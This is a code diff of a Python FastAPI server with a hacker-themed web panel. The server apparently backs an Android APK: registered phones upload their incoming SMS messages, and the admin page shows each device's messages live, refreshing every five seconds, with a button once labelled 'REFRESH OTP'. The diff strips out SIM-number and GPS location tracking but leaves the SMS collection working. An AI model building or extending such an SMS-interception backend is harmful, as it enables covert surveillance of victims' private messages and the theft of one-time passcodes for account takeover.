@@ -15,9 +15,7 @@ def init_db():
         CREATE TABLE IF NOT EXISTS devices (
             id INTEGER PRIMARY KEY AUTOINCREMENT,
             device_key TEXT UNIQUE NOT NULL,
-            device_name TEXT NOT NULL,
-            sim_number TEXT,
-            last_location TEXT
+            device_name TEXT NOT NULL
         )
     """)
     conn.execute("""
@@ -39,22 +37,13 @@ def generate_device_key():
 
 # ================= APIS FOR APK =================
 @app.post("/api/register")
-async def register_device(device_name: str = Form(...), sim_number: str = Form(default="Unknown")):
+async def register_device(device_name: str = Form(...)):
     key = generate_device_key()
     conn = sqlite3.connect(DB_PATH)
-    conn.execute("INSERT INTO devices (device_key, device_name, sim_number) VALUES (?, ?, ?)", (key, device_name, sim_number))
+    conn.execute("INSERT INTO devices (device_key, device_name) VALUES (?, ?)", (key, device_name))
     conn.commit()
     conn.close()
     return {"status": "ok", "device_key": key}
-
-@app.post("/api/location")
-async def update_location(device_key: str = Form(...), latitude: str = Form(...), longitude: str = Form(...)):
-    loc_str = f"{latitude},{longitude}"
-    conn = sqlite3.connect(DB_PATH)
-    conn.execute("UPDATE devices SET last_location = ? WHERE device_key = ?", (loc_str, device_key))
-    conn.commit()
-    conn.close()
-    return {"status": "ok"}
 
 @app.post("/api/sms")
 async def receive_sms(device_key: str = Form(...), sender: str = Form(...), message: str = Form(...)):
@@ -68,11 +57,9 @@ async def receive_sms(device_key: str = Form(...), sender: str = Form(...), mess
 @app.get("/api/live_data/{device_key}")
 async def get_live_data(device_key: str):
     conn = sqlite3.connect(DB_PATH)
-    device = conn.execute("SELECT last_location FROM devices WHERE device_key = ?", (device_key,)).fetchone()
     sms_rows = conn.execute("SELECT sender, message, timestamp FROM sms WHERE device_key = ? ORDER BY id DESC", (device_key,)).fetchall()
     conn.close()
     return {
-        "location": device[0] if device and device[0] else "None",
         "sms": [{"sender": r[0], "message": r[1], "timestamp": r[2]} for r in sms_rows]
     }
 
@@ -91,26 +78,17 @@ CSS_STYLE = """
     * { margin:0; padding:0; box-sizing:border-box; font-family:'Courier New', monospace; }
     body { background:#000; color:#00ff41; min-height:100vh; padding:15px; display:flex; justify-content:center; }
     .container { width:100%; max-width:1100px; display:flex; flex-direction:column; gap:15px; }
-    
-    /* Matrix Background */
     canvas { position:fixed; top:0; left:0; width:100%; height:100%; z-index:-1; opacity:0.15; }
-    
     .box { border:1px solid #00ff41; padding:15px; background:rgba(0,10,0,0.85); box-shadow:0 0 15px rgba(0,255,65,0.2); border-radius:5px; }
     h1, h2, h3 { margin-bottom:10px; text-shadow:0 0 5px #00ff41; }
     input { width:100%; padding:12px; background:#000; border:1px solid #00ff41; color:#00ff41; margin-bottom:10px; outline:none; border-radius:3px; }
     button { background:#00ff41; color:#000; border:none; padding:10px 15px; font-weight:bold; cursor:pointer; border-radius:3px; text-transform:uppercase; }
     button:hover { background:#fff; box-shadow:0 0 10px #fff; }
     a { color:#00d4ff; text-decoration:none; font-weight:bold; }
-    a:hover { text-decoration:underline; }
-    
     .header-bar { display:flex; justify-content:space-between; align-items:center; }
-    
     .admin-grid { display:grid; grid-template-columns:1fr; gap:15px; }
-    @media (min-width: 768px) { .admin-grid { grid-template-columns:1fr 1fr; } }
-    
     .sms-item { border-bottom:1px solid #00ff4133; padding:10px 0; font-size:14px; }
     .sms-box { border:1px solid #00ff4155; padding:10px; height:500px; overflow-y:auto; background:#000; }
-    
     .device-grid { display:grid; grid-template-columns:1fr; gap:15px; }
     @media (min-width: 768px) { .device-grid { grid-template-columns:1fr 1fr 1fr; } }
 </style>
@@ -125,7 +103,6 @@ CSS_STYLE = """
     const columns = canvas.width / fontSize;
     const drops = [];
     for (let x = 0; x < columns; x++) drops[x] = 1;
-
     function drawMatrix() {
         ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
         ctx.fillRect(0, 0, canvas.width, canvas.height);
@@ -179,31 +156,19 @@ async def owner_panel(request: Request):
     <div class="container">
         <div class="header-bar box">
             <h1>&gt;_ OWNER_PANEL</h1>
-            <a href='/owner/logout' style='color:red; border:1px solid red; padding:5px 10px; border-radius:3px;'>LOGOUT</a>
+            <a href='/owner/logout' style='color:red; border:1px solid red; padding:5px 10px;'>LOGOUT</a>
         </div>
-        
         <div class="box" style="text-align:center;">
             <h2>TOTAL_DEVICES: <span style="color:#00d4ff;">{len(devices)}</span></h2>
         </div>
-        
         <div class="device-grid">
     """
-    
     for d in devices:
-        # Location link check
-        if d[4]: # last_location
-            loc_html = f"<a href='https://maps.google.com/?q={d[4]}' target='_blank'>📍 View Live Location</a>"
-        else:
-            loc_html = "<span style='color:gray;'>No Location Yet</span>"
-
         html += f"""
             <div class="box">
                 <h3>📱 {d[2]}</h3>
-                <p style="margin-bottom:8px;"><b>SIM:</b> {d[3]}</p>
                 <p style="margin-bottom:8px; word-break:break-all;"><b>Key:</b> <code style='color:yellow;'>{d[1]}</code></p>
-                <p style="margin-bottom:15px;"><b>Loc:</b> {loc_html}</p>
-                
-                <div style="display:flex; gap:10px;">
+                <div style="display:flex; gap:10px; margin-top:15px;">
                     <a href='/admin?key={d[1]}' style="flex:1;"><button style="width:100%; background:#00d4ff;">LIVE SMS</button></a>
                     <form action='/owner/delete_device' method='POST' onsubmit="return confirm('Revoke this device?');" style="flex:1;">
                         <input type='hidden' name='device_key' value='{d[1]}'>
@@ -212,7 +177,6 @@ async def owner_panel(request: Request):
                 </div>
             </div>
         """
-    
     html += "</div></div>"
     return HTMLResponse(html)
 
@@ -226,7 +190,7 @@ async def admin_panel(key: str = None):
             <div class="box">
                 <h2>&gt;_ ADMIN_ACCESS</h2>
                 <form>
-                    <input name='key' placeholder='Enter Device Key (DEV-XXXX)' required>
+                    <input name='key' placeholder='Enter Device Key' required>
                     <button type='submit' style="width:100%;">ACCESS DEVICE</button>
                 </form>
             </div>
@@ -246,42 +210,21 @@ async def admin_panel(key: str = None):
             <h2>&gt;_ ADMIN: {device[2]}</h2>
             <a href='/owner'>[ Back to Owner ]</a>
         </div>
-        
-        <div class="admin-grid">
-            <!-- Location Box -->
-            <div class="box">
-                <h3 style="border-bottom:1px solid #00ff4155; padding-bottom:10px; margin-bottom:15px;">Live Location:</h3>
-                <div id="locationBox" style="font-size:16px; margin-bottom:20px;">Fetching location...</div>
+        <div class="box" style="display:flex; flex-direction:column;">
+            <div style="display:flex; justify-content:space-between; align-items:center; border-bottom:1px solid #00ff4155; padding-bottom:10px; margin-bottom:15px;">
+                <h3>Live SMS Logs:</h3>
+                <button onclick="fetchData('{key}')" style="padding:5px 10px; font-size:12px;">REFRESH SMS</button>
             </div>
-
-            <!-- SMS Box -->
-            <div class="box" style="display:flex; flex-direction:column;">
-                <div style="display:flex; justify-content:space-between; align-items:center; border-bottom:1px solid #00ff4155; padding-bottom:10px; margin-bottom:15px;">
-                    <h3>Live SMS Logs:</h3>
-                    <button onclick="fetchData('{key}')" style="padding:5px 10px; font-size:12px;">REFRESH OTP</button>
-                </div>
-                <div id="smsBox" class="sms-box">
-                    Loading SMS...
-                </div>
+            <div id="smsBox" class="sms-box">
+                Loading SMS...
             </div>
         </div>
     </div>
-
     <script>
-        // Auto Refresh Data every 5 seconds
         function fetchData(deviceKey) {{
             fetch('/api/live_data/' + deviceKey)
             .then(res => res.json())
             .then(data => {{
-                // Update Location
-                const locBox = document.getElementById('locationBox');
-                if (data.location && data.location !== 'None') {{
-                    locBox.innerHTML = `<a href='https://maps.google.com/?q=${{data.location}}' target='_blank' style='font-size:18px;'>📍 Click to View Live Map</a>`;
-                }} else {{
-                    locBox.innerText = "No Location Data Available";
-                }}
-
-                // Update SMS
                 const smsBox = document.getElementById('smsBox');
                 if (data.sms.length === 0) {{
                     smsBox.innerHTML = "No SMS received yet.";
@@ -296,11 +239,9 @@ async def admin_panel(key: str = None):
                 }}
             }}).catch(e => console.log(e));
         }}
-
-        // Initial load and set interval for auto refresh
         window.onload = () => {{
             fetchData('{key}');
-            setInterval(() => fetchData('{key}'), 5000); // Har 5 second me update hoga
+            setInterval(() => fetchData('{key}'), 5000);
         }};
     </script>
     """
